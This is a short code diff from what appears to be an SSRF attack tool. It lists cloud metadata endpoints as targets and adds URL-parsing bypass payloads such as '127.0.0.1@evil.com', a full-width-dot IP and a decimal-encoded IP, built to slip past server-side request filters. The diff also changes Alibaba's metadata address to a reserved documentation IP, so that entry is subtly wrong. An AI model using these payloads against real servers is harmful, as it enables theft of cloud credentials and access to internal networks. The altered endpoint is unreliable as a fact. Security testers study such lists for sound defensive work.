@@ -241,7 +241,7 @@ cloud_metadata = {
     "aws": "http://169.254.169.254/latest/meta-data/",
     "gcp": "http://metadata.google.internal/computeMetadata/v1/",
     "azure": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
-    "alibaba": "http://100.100.100.200/latest/meta-data/",
+    "alibaba": "http://198.51.100.200/latest/meta-data/",
 }
 
 def verify_ssrf(url, param):
@@ -276,7 +276,7 @@ protocol_payloads = [
 
 # URL解析绕过
 bypass_payloads = [
-    "http://<EMAIL-REDACTED>",            # @ 绕过
+    "http://127.0.0.1@evil.com",            # @ 绕过
     "http://evil.com#@127.0.0.1",           # # 绕过
     "http://127。0。0。1",                    # Unicode点
     "http://2130706433",                     # 十进制IP
